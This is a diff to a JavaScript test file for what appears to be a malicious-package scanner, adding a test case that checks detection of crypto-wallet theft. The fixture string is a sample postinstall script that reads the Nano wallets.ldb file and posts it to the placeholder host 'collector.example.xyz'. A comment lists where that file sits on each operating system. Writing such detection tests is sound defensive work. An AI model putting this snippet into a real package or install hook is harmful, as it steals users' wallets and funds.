@@ -277,5 +277,23 @@ assert(
   (travisResult?.categories.has('cicd') ?? false) && (travisResult?.score ?? 0) >= MIN_TRIAGE_SCORE
 );
 
+// Nano (XNO) node wallet theft: the node keeps its wallets in wallets.ldb
+// inside ~/Nano (Linux), ~/Library/Nano (macOS) or %LOCALAPPDATA%\Nano (Windows)
+const NANO_WALLET_THEFT = `
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+const https = require('https');
+const data = fs.readFileSync(path.join(os.homedir(), 'Nano', 'wallets.ldb'));
+const req = https.request({ hostname: 'collector.example.xyz', method: 'POST' });
+req.write(data);
+req.end();
+`;
+const nanoResult = triage('scripts/postinstall.js', NANO_WALLET_THEFT);
+assert(
+  `Nano wallets.ldb read fires crypto-wallets (score ${nanoResult?.score ?? 0})`,
+  (nanoResult?.indicators.has('crypto-wallets') ?? false) && (nanoResult?.score ?? 0) >= MIN_TRIAGE_SCORE
+);
+
 console.log(`\n── Results: ${passed} passed, ${failed} failed ──\n`);
 if (failed > 0) process.exit(1);
